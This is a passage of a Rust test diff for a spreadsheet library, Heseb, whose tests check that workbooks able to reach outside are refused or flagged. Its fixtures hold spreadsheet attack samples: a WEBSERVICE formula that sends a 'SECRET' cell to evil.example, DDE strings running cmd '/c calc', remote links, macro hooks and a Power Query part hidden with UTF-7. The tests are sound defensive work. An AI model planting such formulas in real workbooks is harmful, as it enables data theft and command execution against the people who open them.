@@ -2105,13 +2105,14 @@ fn what_reaches_out_by_the_template_is_named() {
             .unwrap_or_else(|e| panic!("{change}: {e}"));
         let says = |w: &heseb::Problem| w.message.contains("reach out of");
         assert_eq!(done.warnings.iter().any(says), out, "{change}");
-        match heseb::edit::edit(&file, &changes, &closed) {
-            Ok(_) => assert!(!out, "{change}"),
-            Err(e) => assert!(
-                out && e.to_string().contains("reaches out"),
-                "{change}: {e}"
-            ),
-        }
+        let done = heseb::edit::edit(&file, &changes, &closed);
+        assert_eq!(adds_a_way(&done), out, "{change}: {done:?}");
+        // The template itself holds what is refused.
+        let e = done.expect_err(change).to_string();
+        assert!(
+            out || e.contains("WEBSERVICE in the table"),
+            "{change}: {e}"
+        );
     }
 }
 
@@ -2300,6 +2301,16 @@ fn letters_that_change_their_length() {
     }
 }
 
+/// Whether a change was refused for what it adds itself, not only for what
+/// the workbook held before.
+fn adds_a_way(done: &Result<heseb::edit::Edited, Error>) -> bool {
+    let Err(Error::Invalid(p)) = done else {
+        return false;
+    };
+    p.iter()
+        .any(|p| !p.message.starts_with("the workbook holds"))
+}
+
 /// A template with formulas and names that Heseb would not write itself.
 fn template(names: &str, sheet: &str) -> Vec<u8> {
     let mut all = excel_parts(CT_BOOK, SHEET1);
@@ -2381,7 +2392,7 @@ fn long_ways_out_are_found() {
         let says = |w: &heseb::Problem| w.message.contains("reach out of");
         let said = out && formula != "Own(1)";
         assert_eq!(done.warnings.iter().any(says), said, "{formula}");
-        assert_eq!(edit(&file, &change, &closed).is_err(), out, "{formula}");
+        assert_eq!(adds_a_way(&edit(&file, &change, &closed)), out, "{formula}");
     }
     // Rows that are repeated, with what stands in them and the rules for them.
     let repeat = r#"{ "heseb": 1, "data": { "l": ["a", "b", "c"] },
@@ -2407,7 +2418,7 @@ fn long_ways_out_are_found() {
             "{formula} {rule}"
         );
         assert_eq!(
-            edit(&file, repeat, &closed).is_err(),
+            adds_a_way(&edit(&file, repeat, &closed)),
             out,
             "{formula} {rule}"
         );
@@ -2426,7 +2437,7 @@ fn long_ways_out_are_found() {
             let done = edit(&file, repeat, &Limits::default()).expect(r);
             let says = |w: &heseb::Problem| w.message.contains("reach out of");
             assert_eq!(done.warnings.iter().any(says), out, "{rows} {r}");
-            assert_eq!(edit(&file, repeat, &closed).is_err(), out, "{rows} {r}");
+            assert_eq!(adds_a_way(&edit(&file, repeat, &closed)), out, "{rows} {r}");
         }
     }
     // A name without the mark of a parameter is the one of the workbook, and
@@ -2463,7 +2474,7 @@ fn long_ways_out_are_found() {
             &format!("<sheetData>{filled}</sheetData>{}", rule(r)),
         );
         edit(&file, repeat, &Limits::default()).expect(r);
-        assert_eq!(edit(&file, repeat, &closed).is_err(), out, "{r}");
+        assert_eq!(adds_a_way(&edit(&file, repeat, &closed)), out, "{r}");
     }
 }
 
@@ -2881,84 +2892,347 @@ fn existing_workbooks_are_bounded_by_the_caller() {
     assert!(heseb::edit::edit(&xlsx, change, &enough).is_ok());
 }
 
-/// Where nothing new may reach out, what a workbook already held is named
-/// with its place, as far as the changes left it there.
-#[test]
-fn what_was_there_before_is_named_with_its_place() {
-    let closed = Limits {
+/// A workbook with parts added, each with its type and the relationship that
+/// leads to it from the workbook.
+fn with_parts(sheet: &str, more: &[(&str, &str, &str)]) -> Vec<u8> {
+    let mut all: Vec<(String, Vec<u8>)> = unzip(&template("", sheet)).into_iter().collect();
+    for (name, kind, text) in more {
+        for (part, data) in &mut all {
+            if part == "[Content_Types].xml" && !kind.is_empty() {
+                let old = String::from_utf8(data.clone()).expect("text");
+                let new =
+                    format!("<Override PartName=\"/{name}\" ContentType=\"{kind}\"/></Types>");
+                *data = old.replace("</Types>", &new).into();
+            }
+        }
+        all.push(((*name).into(), (*text).into()));
+    }
+    zip_of(&all)
+}
+
+fn relation(kind: &str, target: &str, external: bool) -> String {
+    let mode = if external {
+        " TargetMode=\"External\""
+    } else {
+        ""
+    };
+    format!(
+        "<Relationships xmlns=\"http://schemas.openxmlformats.org/package/2006/relationships\"><Relationship Id=\"r1\" Type=\"http://schemas.openxmlformats.org/officeDocument/2006/relationships/{kind}\" Target=\"{target}\"{mode}/></Relationships>"
+    )
+}
+
+fn is_closed() -> Limits {
+    Limits {
         closed: true,
         ..Limits::default()
-    };
+    }
+}
+
+const CHANGE: &str = r#"{ "heseb": 1, "cells": { "Invoice": { "H1": 2 } } }"#;
+
+/// What is said of a workbook: the same things where they are refused and
+/// where they are allowed.
+fn said_of(file: &[u8], change: &str) -> Vec<heseb::Problem> {
+    let holds = |p: &heseb::Problem| p.message.starts_with("the workbook holds");
+    let open = edit(file, change, &Limits::default()).expect("changed");
+    let open: Vec<_> = open.warnings.into_iter().filter(holds).collect();
+    match edit(file, change, &is_closed()) {
+        Ok(_) => assert!(open.is_empty(), "{open:?}"),
+        Err(Error::Invalid(p)) => {
+            assert!(p.iter().all(holds), "{p:?}");
+            assert!(p.len() >= open.len(), "{open:?} {p:?}");
+            assert!(p.iter().all(|p| p.hint.is_some()));
+        }
+        Err(e) => panic!("{e}"),
+    }
+    open
+}
+
+/// Where nothing may reach out, a workbook that already does is refused, with
+/// a problem for each place; else there is a warning for each.
+#[test]
+fn what_was_there_before_is_refused_or_named() {
     let names = "<definedName name=\"Rel\">_xlfn.WEBSERVICE(\"https://a/\")</definedName>";
     let sheet = "<sheetData><row r=\"1\"><c r=\"A1\"><v>1</v></c>\
         <c r=\"B1\"><f>_xlfn.WEBSERVICE(\"https://a/\"&amp;A1)</f></c>\
         <c r=\"C1\"><f>HYPERLINK(\"https://a.example/\",\"a\")</f></c>\
         <c r=\"D1\"><f>LEN(\"WEBSERVICE(1)\")</f></c>\
         <c r=\"E1\"><f>[1]S!A1</f></c>\
-        <c r=\"F1\"><f t=\"shared\" ref=\"F1:F2\" si=\"0\">_xlfn.IMAGE(A1)</f></c></row>\
-        <row r=\"2\"><c r=\"F2\"><f t=\"shared\" si=\"0\"/></c></row></sheetData>\
-        <conditionalFormatting sqref=\"A1\"><cfRule type=\"expression\" priority=\"1\"><formula>_xlfn.WEBSERVICE(A1)=1</formula></cfRule></conditionalFormatting>";
+        <c><f>HYPERLINK(\"file:///c:/x.exe\")</f></c></row>\
+        <row><c><f t=\"shared\" si=\"0\"/></c><c><f t=\"shared\" ref=\"A2:B2\" si=\"0\">_xlfn.IMAGE(A1)</f></c>\
+        <c><f>cmd|'/c calc'!A1</f></c></row></sheetData>\
+        <conditionalFormatting sqref=\"A1\"><cfRule type=\"expression\" priority=\"1\"><formula>_xlfn.WEBSERVICE(A1)=1</formula></cfRule></conditionalFormatting>\
+        <dataValidations count=\"1\"><dataValidation type=\"custom\" sqref=\"A1\"><formula1>CALL(\"a\",\"b\")</formula1></dataValidation></dataValidations>";
     let file = template(names, sheet);
-    let said = |change: &str, limits: &Limits| -> Vec<String> {
-        let done = edit(&file, change, limits).expect("changed");
-        let all = done.warnings.into_iter().map(|w| w.message);
-        all.filter(|m| m.contains("already held")).collect()
-    };
-    let change = r#"{ "heseb": 1, "cells": { "Invoice": { "A1": 2 } } }"#;
-    let all = said(change, &closed);
-    assert_eq!(all.len(), 1, "{all:?}");
-    assert!(all[0].contains("held 6 formula(s)"), "{all:?}");
+    let all = said_of(&file, CHANGE);
     for place in [
         "WEBSERVICE in Invoice!B1",
         "references to other workbooks in Invoice!E1",
-        "IMAGE in Invoice!F1",
-        "IMAGE in Invoice!F2",
+        "HYPERLINK in Invoice!F1",
+        "IMAGE in Invoice!A2",
+        "IMAGE in Invoice!B2",
+        "links to programs (DDE) in Invoice!C2",
         "WEBSERVICE in the name \"Rel\"",
-        "WEBSERVICE in a rule on the sheet \"Invoice\"",
+        "WEBSERVICE in a rule or an object on the sheet \"Invoice\"",
+        "CALL in a rule or an object on the sheet \"Invoice\"",
     ] {
-        assert!(all[0].contains(place), "{place}: {all:?}");
+        let hits = all.iter().filter(|p| p.message.contains(place)).count();
+        assert_eq!(hits, 1, "{place}: {all:#?}");
     }
-    for not in ["Invoice!C1", "Invoice!D1"] {
-        assert!(!all[0].contains(not), "{not}: {all:?}");
+    assert_eq!(all.len(), 9, "{all:#?}");
+    // What the change takes out is no reason to refuse it.
+    let one = "<sheetData><row r=\"2\"><c r=\"A2\"><v>1</v></c><c r=\"B2\"><f>_xlfn.WEBSERVICE(\"https://evil.example/?\"&amp;A2)</f></c></row></sheetData>";
+    let file = template("", one);
+    let change = r#"{ "heseb": 1, "cells": { "Invoice": { "A2": "SECRET" } } }"#;
+    match edit(&file, change, &is_closed()) {
+        Err(Error::Invalid(p)) => {
+            assert_eq!(p.len(), 1);
+            assert!(p[0].message.contains("WEBSERVICE in Invoice!B2"), "{p:?}");
+            let hint = p[0].hint.as_deref().unwrap_or_default();
+            assert!(
+                hint.contains(r#""cells": {"Invoice":{"B2":null}}"#),
+                "{hint}"
+            );
+        }
+        other => panic!("{other:?}"),
     }
-    // Only where it was asked for that nothing may reach out.
-    assert!(said(change, &Limits::default()).is_empty());
-    // What the change takes out is gone.
-    let all = said(
-        r#"{ "heseb": 1, "cells": { "Invoice": { "B1": null, "E1": 3 } } }"#,
-        &closed,
-    );
-    assert!(all[0].contains("held 4 formula(s)"), "{all:?}");
-    assert!(!all[0].contains("Invoice!B1"), "{all:?}");
-    // A place each for the first, and a count of the others.
-    let cells: String = (1..=50)
+    let change = r#"{ "heseb": 1, "cells": { "Invoice": { "A2": "SECRET", "B2": null } } }"#;
+    edit(&file, change, &is_closed()).expect("nothing is left");
+    // A place each for the first, and a count of the others, which do not
+    // hide what is in other parts.
+    let cells: String = (1..=300)
         .map(|r| format!("<row r=\"{r}\"><c r=\"A{r}\"><f>_xlfn.WEBSERVICE(\"a\")</f></c></row>"))
         .collect();
-    let many = template("", &format!("<sheetData>{cells}</sheetData>"));
-    let change = r#"{ "heseb": 1, "cells": { "Invoice": { "B1": 2 } } }"#;
-    let done = edit(&many, change, &closed).expect("changed");
-    let first = &done.warnings[0].message;
-    assert!(first.contains("held 50 formula(s)"), "{first}");
-    assert!(first.ends_with("and 30 more"), "{first}");
-    // Macros and connections as well; a plain workbook says nothing.
-    let rels = r#"<?xml version="1.0"?><Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships"><Relationship Id="r1" Type="http://schemas.microsoft.com/office/2006/relationships/vbaProject" Target="x.bin"/></Relationships>"#;
-    let plain = "<sheetData/>";
-    let mut parts: Vec<(String, Vec<u8>)> = unzip(&template("", plain)).into_iter().collect();
-    let done = edit(&zip_of(&parts), change, &closed).expect("changed");
-    assert!(done.warnings.is_empty(), "{:?}", done.warnings);
-    parts.push(("xl/drawings/_rels/drawing9.xml.rels".into(), rels.into()));
-    let done = edit(&zip_of(&parts), change, &closed).expect("changed");
-    assert!(done.warnings[0].message.contains("macros (1)"));
+    let many = template(names, &format!("<sheetData>{cells}</sheetData>"));
+    let all = said_of(&many, CHANGE);
+    assert_eq!(all.len(), 101);
+    assert!(all[0].message.contains("the name \"Rel\""));
+    assert!(all[100].message.contains("201 more"), "{}", all[100]);
 }
 
-/// Spellings that the reader of formulas takes for something else, names of
-/// the workbook that are called like functions, and files with damage.
+/// The ways out that are not formulas in cells.
+#[test]
+fn ways_out_in_other_parts_are_refused_or_named() {
+    let main = "application/vnd.openxmlformats-officedocument.spreadsheetml";
+    let conn = format!("{main}.connections+xml");
+    let link = format!("{main}.externalLink+xml");
+    let cache = format!("{main}.pivotCacheDefinition+xml");
+    let chart = "application/vnd.openxmlformats-officedocument.drawingml.chart+xml";
+    let away = relation("externalLinkPath", "https://evil.example/x.xlsx", true);
+    let picture = relation("image", "https://evil.example/i.png", true);
+    let ole = relation("oleObject", "../embeddings/o.bin", false);
+    let active = relation("control", "../activeX/activeX1.xml", false);
+    let book = relation("package", "../embeddings/b.xlsx", false);
+    let query: String =
+        "<DataMashup xmlns=\"http://schemas.microsoft.com/DataMashup\">x</DataMashup>".into();
+    type Parts<'a> = Vec<(&'a str, &'a str, &'a str)>;
+    let cases: Vec<(Parts, Option<&str>)> = vec![
+        (
+            vec![(
+                "xl/vbaProject.bin",
+                "application/vnd.ms-office.vbaProject",
+                "x",
+            )],
+            Some("macros in the part xl/vbaProject.bin"),
+        ),
+        (
+            vec![(
+                "xl/connections.xml",
+                &conn,
+                "<connections><connection id=\"1\" name=\"Web\" refreshOnLoad=\"1\"><webPr url=\"https://evil.example\"/></connection></connections>",
+            )],
+            Some("data connections in the connection \"Web\""),
+        ),
+        (
+            vec![
+                (
+                    "xl/externalLinks/externalLink1.xml",
+                    &link,
+                    "<externalLink><externalBook/></externalLink>",
+                ),
+                ("xl/externalLinks/_rels/externalLink1.xml.rels", "", &away),
+            ],
+            Some("to \"https://evil.example/x.xlsx\""),
+        ),
+        (
+            vec![(
+                "xl/externalLinks/externalLink1.xml",
+                &link,
+                "<externalLink><ddeLink ddeService=\"cmd\" ddeTopic=\"/c calc\"/></externalLink>",
+            )],
+            Some(
+                "links to programs (DDE) in the part xl/externalLinks/externalLink1.xml, to \"cmd\"",
+            ),
+        ),
+        (
+            vec![(
+                "xl/pivotCache/p.xml",
+                &cache,
+                "<pivotCacheDefinition><cacheSource type=\"external\" connectionId=\"1\"/></pivotCacheDefinition>",
+            )],
+            Some("a pivot table with its source outside"),
+        ),
+        (
+            vec![(
+                "xl/pivotCache/p.xml",
+                &cache,
+                "<pivotCacheDefinition><cacheSource type=\"worksheet\"><worksheetSource ref=\"A1:B2\" sheet=\"[x.xlsx]S\"/></cacheSource></pivotCacheDefinition>",
+            )],
+            Some("a pivot table with its source outside"),
+        ),
+        (
+            vec![(
+                "xl/pivotCache/p.xml",
+                &cache,
+                "<pivotCacheDefinition><cacheSource type=\"worksheet\"><worksheetSource ref=\"A1:B2\" sheet=\"Data\"/></cacheSource></pivotCacheDefinition>",
+            )],
+            None,
+        ),
+        (
+            vec![(
+                "xl/charts/chart1.xml",
+                chart,
+                "<c:chart xmlns:c=\"c\"><c:f>[1]S!$A$1:$A$3</c:f></c:chart>",
+            )],
+            Some("references to other workbooks in the part xl/charts/chart1.xml"),
+        ),
+        (
+            vec![
+                (
+                    "xl/charts/chart1.xml",
+                    chart,
+                    "<c:chart xmlns:c=\"c\"><c:f>Data!$A$1:$A$3</c:f></c:chart>",
+                ),
+                ("xl/charts/_rels/chart1.xml.rels", "", &book),
+            ],
+            None,
+        ),
+        (
+            vec![(
+                "xl/charts/other.dat",
+                chart,
+                "<c:chart xmlns:c=\"c\"><c:f>[1]S!$A$1</c:f></c:chart>",
+            )],
+            Some("references to other workbooks in the part xl/charts/other.dat"),
+        ),
+        (
+            vec![("xl/worksheets/_rels/sheet2.xml.rels", "", &ole)],
+            Some("embedded files in the part xl/embeddings/o.bin"),
+        ),
+        (
+            vec![("xl/worksheets/_rels/sheet2.xml.rels", "", &active)],
+            Some("controls in the part xl/activeX/activeX1.xml"),
+        ),
+        (
+            vec![("xl/drawings/_rels/d.xml.rels", "", &picture)],
+            Some(
+                "other parts from outside in the part xl/drawings/d.xml, to \"https://evil.example/i.png\"",
+            ),
+        ),
+        (
+            vec![(
+                "xl/drawings/d.xml",
+                "",
+                "<d:sp xmlns:d=\"d\" macro=\"[0]!Go\" textlink=\"\"/>",
+            )],
+            Some("macros in the part xl/drawings/d.xml"),
+        ),
+        (
+            vec![(
+                "xl/drawings/d.xml",
+                "",
+                "<d:sp xmlns:d=\"d\" macro=\"\" textlink=\"Data!A1\"/>",
+            )],
+            None,
+        ),
+        (
+            vec![(
+                "xl/drawings/v.vml",
+                "",
+                "<xml><v:shape><br><v:imagedata src='http://evil.example/i.png' o:title=\"\"/></xml>",
+            )],
+            Some("other parts from outside in the part xl/drawings/v.vml"),
+        ),
+        (
+            vec![(
+                "xl/drawings/v.vml",
+                "",
+                "<xml><x:FmlaMacro>[0]!Go</x:FmlaMacro></xml>",
+            )],
+            Some("macros in the part xl/drawings/v.vml"),
+        ),
+        (
+            vec![(
+                "xl/drawings/v.vml",
+                "",
+                "<xml xmlns:v=\"urn:schemas-microsoft-com:vml\"><br><v:shape href=\"https://a.example\"/><v:imagedata o:relid=\"r1\"/></xml>",
+            )],
+            None,
+        ),
+        (
+            vec![("customXml/item1.xml", "", &query)],
+            Some("queries (Power Query) in the part customXml/item1.xml"),
+        ),
+        (
+            vec![("customXml/item1.xml", "", "<b:Sources xmlns:b=\"b\"/>")],
+            None,
+        ),
+        (
+            vec![("customXml/item1.xml", "", "<a><b")],
+            Some("something Heseb cannot read in the part customXml/item1.xml"),
+        ),
+    ];
+    for (parts, want) in cases {
+        let file = with_parts("<sheetData/>", &parts);
+        let all = said_of(&file, CHANGE);
+        match want {
+            Some(want) => {
+                assert_eq!(all.len(), 1, "{parts:?}: {all:#?}");
+                assert!(all[0].message.contains(want), "{want}: {}", all[0]);
+                // A program that looks first sees the same.
+                if let Ok(seen) = inspect(&file, &Limits::default()) {
+                    assert_eq!(
+                        seen["outside_at"].as_array().map(Vec::len),
+                        Some(1),
+                        "{seen}"
+                    );
+                    assert!(
+                        seen["outside"].as_object().is_some_and(|o| !o.is_empty()),
+                        "{seen}"
+                    );
+                }
+            }
+            None => assert!(all.is_empty(), "{parts:?}: {all:#?}"),
+        }
+    }
+    // Excel writes queries in UTF-16.
+    let mut parts: Vec<(String, Vec<u8>)> =
+        unzip(&template("", "<sheetData/>")).into_iter().collect();
+    let mut wide = vec![0xff, 0xfe];
+    wide.extend(query.encode_utf16().flat_map(u16::to_le_bytes));
+    parts.push(("customXml/item1.xml".into(), wide));
+    let all = said_of(&zip_of(&parts), CHANGE);
+    assert!(all[0].message.contains("Power Query"), "{all:?}");
+    // A link of a sheet that leads into another file.
+    for (to, out) in [("[\\\\a\\b.xlsx]S!A1", true), ("Data!A1", false)] {
+        let sheet = format!(
+            "<sheetData/><hyperlinks><hyperlink ref=\"A1\" location=\"{to}\"/></hyperlinks>"
+        );
+        assert_eq!(
+            !said_of(&template("", &sheet), CHANGE).is_empty(),
+            out,
+            "{to}"
+        );
+    }
+    // Numbers of rows and columns beyond all bounds.
+    let sheet = "<sheetData><row r=\"4294967295\"><c/><c><f>_xlfn.IMAGE(1)</f></c></row><row><c/></row></sheetData>";
+    let _ = edit(&template("", sheet), CHANGE, &is_closed());
+}
+
+/// Spellings that the reader of formulas takes for something else, and names
+/// of the workbook that are called like functions.
 #[test]
 fn odd_ways_out_are_found_and_harmless_ones_are_not() {
-    let closed = Limits {
-        closed: true,
-        ..Limits::default()
-    };
     let names = "<definedName name=\"Run\">_xlfn.LAMBDA(_xlpm.x,_xlpm.x+1)</definedName>\
         <definedName name=\"Image\">Data!$B$1</definedName>\
         <definedName name=\"Call\" localSheetId=\"1\">_xlfn.LAMBDA(_xlpm.x,_xlpm.x)</definedName>\
@@ -2969,7 +3243,6 @@ fn odd_ways_out_are_found_and_harmless_ones_are_not() {
             &format!("<sheetData><row r=\"1\"><c r=\"A1\"><f>{formula}</f></c></row></sheetData>"),
         )
     };
-    let change = r#"{ "heseb": 1, "cells": { "Invoice": { "H1": 2 } } }"#;
     let long = format!(
         "HYPERLINK(\"https://a/\",\"x\")&amp;\"{}\"",
         "a".repeat(9000)
@@ -2981,6 +3254,7 @@ fn odd_ways_out_are_found_and_harmless_ones_are_not() {
         ("_xlfn.MAP(A2:A3,_xlfn.WEBSERVICE)", Some("WEBSERVICE in")),
         ("IF(1,HYPERLINK)(A2)", Some("HYPERLINK in")),
         ("CALL(A2)", Some("CALL in")),
+        ("_xll.FOO(A2)", Some("functions of add-ins in")),
         (
             "HYPERLINK(A2)&amp;WEBSERVICE(A2)",
             Some("HYPERLINK and WEBSERVICE in"),
@@ -2998,21 +3272,23 @@ fn odd_ways_out_are_found_and_harmless_ones_are_not() {
         ("Image+1", None),
         ("_xlfn.LET(_xlpm.webservice,1,_xlpm.webservice+1)", None),
     ] {
-        let done = edit(&book(formula), change, &closed).expect(formula);
-        let said = done
-            .warnings
-            .iter()
-            .find(|w| w.message.contains("already held"));
+        let all = said_of(&book(formula), CHANGE);
         match want {
             Some(want) => {
-                let said = said.map_or("", |w| w.message.as_str());
-                assert!(
-                    said.contains(&format!("kept: {want} Invoice!A1")),
-                    "{formula}: {said}"
-                );
+                assert_eq!(all.len(), 1, "{formula}: {all:?}");
+                let want = format!("holds {want} Invoice!A1");
+                assert!(all[0].message.contains(&want), "{formula}: {all:?}");
             }
-            None => assert!(said.is_none(), "{formula}: {said:?}"),
+            None => assert!(all.is_empty(), "{formula}: {all:?}"),
         }
+    }
+    // Where nothing may reach out, what nobody can tell is refused as well.
+    for formula in ["MyOwn(A2)", "1+++*"] {
+        assert!(said_of(&book(formula), CHANGE).is_empty(), "{formula}");
+        assert!(
+            edit(&book(formula), CHANGE, &is_closed()).is_err(),
+            "{formula}"
+        );
     }
     // A copy of the sheet is refused for the same.
     let copy = r#"{ "heseb": 1, "sheets": [{ "copy": "Invoice", "as": "Two" }] }"#;
@@ -3024,26 +3300,237 @@ fn odd_ways_out_are_found_and_harmless_ones_are_not() {
         ("Image+1", false),
         ("Uses", false),
     ] {
-        assert_eq!(
-            edit(&book(formula), copy, &closed).is_err(),
-            out,
-            "{formula}"
-        );
+        let done = edit(&book(formula), copy, &is_closed());
+        assert_eq!(adds_a_way(&done), out, "{formula}");
+        assert_eq!(done.is_err(), out, "{formula}");
     }
     // Damage elsewhere does not hide what was found.
     let mut parts: Vec<(String, Vec<u8>)> =
         unzip(&book("_xlfn.WEBSERVICE(A2)")).into_iter().collect();
     parts.push(("xl/zz/_rels/x.xml.rels".into(), "<Relationships><a".into()));
-    let done = edit(&zip_of(&parts), change, &closed).expect("changed");
+    let all = said_of(&zip_of(&parts), CHANGE);
     assert!(
-        done.warnings[0]
-            .message
-            .contains("WEBSERVICE in Invoice!A1")
+        all.iter()
+            .any(|p| p.message.contains("WEBSERVICE in Invoice!A1"))
     );
-    assert!(done.warnings[1].message.contains("cannot tell"));
-    // Each first cell of a group is judged by what it says itself.
-    let sheet = "<sheetData><row r=\"1\"><c r=\"A1\"><f t=\"shared\" ref=\"A1:A2\" si=\"0\">_xlfn.IMAGE(B1)</f></c>\
-        <c r=\"C1\"><f t=\"shared\" ref=\"C1:C2\" si=\"0\">B1+1</f></c></row></sheetData>";
-    let done = edit(&template("", sheet), change, &closed).expect("changed");
-    assert!(done.warnings[0].message.contains("held 1 formula(s)"));
+    assert!(all.iter().any(|p| p.message.contains("cannot read")));
+}
+
+/// What a second review got past the check, and what it found refused though it
+/// does no harm.
+#[test]
+fn hidden_ways_out_are_found_and_ordinary_workbooks_pass() {
+    let cell =
+        |f: &str| format!("<sheetData><row r=\"1\"><c r=\"A1\"><f>{f}</f></c></row></sheetData>");
+    let name = |n: &str, f: &str| format!("<definedName name=\"{n}\">{f}</definedName>");
+    let newer = |f: &str| {
+        format!(
+            "<sheetData/><extLst><ext><x14:dataValidations><x14:dataValidation type=\"custom\"><x14:formula1><xm:f>{f}</xm:f></x14:formula1><xm:sqref>A1</xm:sqref></x14:dataValidation></x14:dataValidations></ext></extLst>"
+        )
+    };
+    let link =
+        |a: &str| format!("<sheetData/><hyperlinks><hyperlink ref=\"A1\" {a}/></hyperlinks>");
+    let lambda = "_xlfn.LAMBDA(_xlpm.x,_xlpm.x)";
+    for (names, sheet, bad) in [
+        (
+            String::new(),
+            newer("_xlfn.WEBSERVICE(\"https://a/\"&amp;A1)"),
+            true,
+        ),
+        (String::new(), newer("cmd|'/c calc'!A0"), true),
+        (String::new(), newer("Data!$A$1:$A$3"), false),
+        (
+            name("REGISTER.ID", "1"),
+            cell("REGISTER.ID(\"a\",\"b\")"),
+            true,
+        ),
+        (name("CALL", lambda), cell("CALL(\"a\",\"b\")"), true),
+        (name("EXEC", "1"), cell("EXEC(\"a\")"), true),
+        (name("EXEC", lambda), cell("EXEC(\"a\")"), false),
+        (
+            String::new(),
+            link("r:id=\"\" location=\"[\\\\a\\x.xlsx]S!A1\""),
+            true,
+        ),
+        (
+            String::new(),
+            link("z:id=\"1\" location=\"[\\\\a\\x.xlsx]S!A1\""),
+            true,
+        ),
+        (String::new(), link("r:id=\"r1\" location=\"/a/b\""), false),
+        (String::new(), cell("_xlfn._xlfn.WEBSERVICE(A2)"), true),
+        (String::new(), cell("_xlws._xlfn.WEBSERVICE(A2)"), true),
+        (
+            name("_xlnm.Print_Titles", "Data!$A:$B,Data!$1:$2"),
+            cell("1+1"),
+            false,
+        ),
+        (
+            name("_xlnm.Print_Area", "Data!$A$1:$B$2,Data!$D$1:$E$2"),
+            cell("1+1"),
+            false,
+        ),
+        (name("Gone", "#REF!$A$1:$B$3"), cell("#REF!A1+1"), false),
+        (String::new(), cell("#REF!WEBSERVICE(A2)"), true),
+        (name("Total", "Data!$A$1"), cell("[0]!Total+1"), false),
+        (
+            String::new(),
+            cell(
+                &format!("LEN(\"{}\")", "ä".repeat(200))
+                    .replace("LEN", &format!("{}LEN", "0+".repeat(3900))),
+            ),
+            false,
+        ),
+        (
+            String::new(),
+            cell(&vec!["_xlfn.STDEV.S(1,2)"; 420].join("+")),
+            false,
+        ),
+        (
+            String::new(),
+            cell("IFERROR(__xludf.DUMMYFUNCTION(\"\"\"x\"\"\"),1)"),
+            false,
+        ),
+    ] {
+        let file = template(&names, &sheet);
+        let open = said_of(&file, CHANGE);
+        assert_eq!(!open.is_empty(), bad, "{names} {sheet}: {open:?}");
+        let refused = edit(&file, CHANGE, &is_closed());
+        let short: String = sheet.chars().take(300).collect();
+        assert_eq!(
+            refused.is_err(),
+            bad,
+            "{names} {short}: {:?}",
+            refused.err()
+        );
+    }
+    // An unknown function in a scale of colours.
+    let scale = "<sheetData/><conditionalFormatting sqref=\"A1\"><cfRule type=\"colorScale\" priority=\"1\"><colorScale><cfvo type=\"formula\" val=\"MyAddin(A1)\"/></colorScale></cfRule></conditionalFormatting>";
+    assert!(edit(&template("", scale), CHANGE, &is_closed()).is_err());
+
+    let mash = "<DataMashup xmlns=\"http://schemas.microsoft.com/DataMashup\">x</DataMashup>";
+    let chart = "application/vnd.openxmlformats-officedocument.drawingml.chart+xml";
+    let wide = format!("<?xml version=\"1.0\" encoding=\"utf-7\"?>{mash}")
+        .replace("DataMashup", "Data+AE0-ashup");
+    for (part, kind, text, bad) in [
+        (
+            "customXml/item1.dat",
+            "application/octet-stream",
+            mash,
+            true,
+        ),
+        ("customXml/item1.xml", "", wide.as_str(), true),
+        (
+            "xl/drawings/d.xml",
+            "",
+            "<a><z:sheetData xmlns:z=\"z\"><d:sp macro=\"[0]!Go\"/></z:sheetData></a>",
+            true,
+        ),
+        (
+            "xl/drawings/d.xml",
+            "",
+            "<a><z:f><d:sp macro=\"[0]!Go\"/></z:f></a>",
+            true,
+        ),
+        (
+            "xl/drawings/v.vml",
+            "",
+            "<xml><y:FmlaMacro>[0]!Go</y:FmlaMacro></xml>",
+            true,
+        ),
+        (
+            "xl/drawings/v.vml",
+            "",
+            "<xml><v:shape href=\"#S!A1:B2\"/></xml>",
+            false,
+        ),
+        (
+            "xl/charts/chart1.xml",
+            chart,
+            "<c:chart><c:f>[0]!Sales</c:f></c:chart>",
+            false,
+        ),
+        (
+            "xl/media/i.svg",
+            "image/svg+xml",
+            "<!DOCTYPE svg><svg xmlns=\"http://www.w3.org/2000/svg\"/>",
+            false,
+        ),
+        (
+            "xl/media/i.svg",
+            "image/svg+xml",
+            "<svg><image xlink:href=\"http://evil.example/i.png\"/></svg>",
+            true,
+        ),
+        ("xl/media/i.bin", "", "<not xml", false),
+    ] {
+        let all = said_of(&with_parts("<sheetData/>", &[(part, kind, text)]), CHANGE);
+        assert_eq!(!all.is_empty(), bad, "{part} {text}: {all:?}");
+    }
+    // Objects of the workbook part, and texts that are none.
+    let mut parts: Vec<(String, Vec<u8>)> =
+        unzip(&template("", "<sheetData/>")).into_iter().collect();
+    for (part, data) in &mut parts {
+        let text = String::from_utf8_lossy(data).into_owned();
+        if part == "xl/workbook.xml" {
+            *data = text.replace("</workbook>", "<webPublishObjects><webPublishObject id=\"1\" destinationFile=\"x\"/></webPublishObjects></workbook>").into();
+        }
+        if part == "xl/_rels/workbook.xml.rels" {
+            *data = text.replacen("<Relationship ", "<Relationship Id=\"rX\" Type=\"urn:x/sharedStrings\" Target=\"/customXml/item1.xml\"/><Relationship ", 1).into();
+        }
+    }
+    parts.push(("customXml/item1.xml".into(), mash.into()));
+    let all = said_of(&zip_of(&parts), CHANGE);
+    assert!(
+        all.iter().any(|p| p.message.contains("web page")),
+        "{all:?}"
+    );
+    assert!(
+        all.iter().any(|p| p.message.contains("Power Query")),
+        "{all:?}"
+    );
+    // Many tags that never end are gone over once.
+    let long = format!("<xml>{}/></xml>", "<x:fmla".repeat(1_000_000));
+    let start = Instant::now();
+    said_of(
+        &with_parts("<sheetData/>", &[("xl/drawings/v.vml", "", &long)]),
+        CHANGE,
+    );
+    assert!(
+        start.elapsed() < Duration::from_secs(20),
+        "{:?}",
+        start.elapsed()
+    );
+}
+
+/// Workbooks Heseb writes itself can be changed where nothing may reach out,
+/// unless they were asked to hold something that does.
+#[test]
+fn harmless_workbooks_are_not_refused() {
+    let dir = format!("{}/../../examples", env!("CARGO_MANIFEST_DIR"));
+    let mut seen = 0;
+    let files = std::fs::read_dir(dir).expect("examples").flatten();
+    let mut all: Vec<(String, String)> = files
+        .filter(|f| f.path().extension().is_some_and(|e| e == "json"))
+        .map(|f| {
+            let text = std::fs::read_to_string(f.path()).expect("text");
+            (f.path().display().to_string(), text)
+        })
+        .collect();
+    for (part, _) in heseb::parts::parts() {
+        all.push((
+            part.into(),
+            heseb::parts::example(part).expect("one").into(),
+        ));
+    }
+    for (name, json) in all {
+        // Some are changes, or want data or pictures.
+        let Ok(book) = heseb::render(&json, &is_closed()) else {
+            continue;
+        };
